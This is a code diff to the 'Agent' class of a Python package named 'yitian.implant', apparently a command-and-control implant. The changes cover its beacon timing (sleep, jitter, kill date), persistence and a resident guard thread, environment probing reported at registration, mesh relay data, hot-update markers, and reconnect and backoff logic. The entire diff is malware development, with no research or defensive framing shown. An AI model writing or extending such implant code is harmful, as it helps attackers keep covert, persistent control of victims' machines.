@@ -35,11 +35,7 @@ class Agent:
                               base64.b64decode(cfg["build_token"]))
         loaded = load_state(self.psk, cfg.get("build_id", ""))
         self._state_patch = {k: v for k, v in loaded.items() if not k.startswith("_")}
-        merged = dict(cfg)
-        for k in ("sleep", "jitter", "kill_date", "rhythm"):
-            if k in self._state_patch:
-                merged[k] = self._state_patch[k]
-        cfg = merged
+        cfg = __import__("yitian.implant.hotcfg", fromlist=["restore_cfg"]).restore_cfg(dict(cfg), self._state_patch)
         self.cfg = cfg
         self.executor = Executor(cfg)
         self.executor._agent = self
@@ -55,7 +51,7 @@ class Agent:
         self.terms = TermManager(self); self.xfers = XferManager(self)
         self.cur_ep = None; self.mode = cfg.get("mode", "session")
         self.running = True
-        self.transport = None; self.registered = False
+        self.transport = None; self.registered = False; self._pending_reconnect = False; self._force_reconnect = False
         self.kill_date = cfg.get("kill_date", "")
         # 常驻看护只允许起一条，避免重连时叠加出多条看护线程
         self._guard_started = False
@@ -116,8 +112,8 @@ class Agent:
             "rhythm": self.rhythm.snapshot(),
             "next": round(max(1.0, self.rhythm.delay(idle_count=self._idle)), 3),
             "endpoint": endpoint_summary(self.cur_ep["cfg"] if self.cur_ep else None),
-            "env": __import__("yitian.implant.envprobe", fromlist=["collect"]).collect(), "relay": __import__("yitian.implant.mesh", fromlist=["relay_info"]).relay_info(self.cfg),
-            "updated_from": os.environ.get("YJ_UPDATED_FROM", ""),
+            "env": __import__("yitian.implant.envprobe", fromlist=["collect"]).collect(), "relay": __import__("yitian.implant.mesh", fromlist=["relay_info"]).relay_info(self.cfg, len(self.executor.streams)),
+            "updated_from": __import__("yitian.implant.hotupdate", fromlist=["updated_from_marker"]).updated_from_marker(),
         }
 
     # ------------------------------------------------------------- 运行 --
@@ -132,6 +128,7 @@ class Agent:
         self._bootstrap_residency()
         self._start_guard()
         while self.running:
+            self._force_reconnect = False
             slot = self.endpoint_pool.select() if self.endpoint_pool.eps else None
             if self.endpoint_pool.eps and slot is None:
                 self._wake.wait(self.endpoint_pool.wait_seconds())
@@ -164,7 +161,10 @@ class Agent:
                 except Exception: pass
             if slot is not None and self.running:
                 self.endpoint_pool.failure(slot)
-            self._backoff()
+            if connected:
+                self._backoff()
+            else:
+                time.sleep(random.uniform(0.5, 1.5))
 
     def _backoff(self):
         base = max(1, self.sleep)
@@ -240,7 +240,7 @@ class Agent:
             self._wake.clear()
             try:
                 tr.send_frame(envelope(MSG_PING, {"ts": int(time.time()), "next": delay}))
-                if time.time() - self._last_rx > max(12, self.sleep * 4 + 5):
+                if time.time() - self._last_rx > max(20, int(self.rhythm.max_delay_bound() * 2 + 15)):
                     break
             except Exception:
                 break
@@ -257,7 +257,7 @@ class Agent:
         envs = tr.roundtrip(envelope(MSG_REGISTER, self._register_body()))
         for e in envs:
             self._handle_env(e, push=False)
-        while self.running:
+        while self.running and not self._force_reconnect:
             delay = self.rhythm.next_delay(self._idle)
             self._wake.wait(delay)
             self._wake.clear()
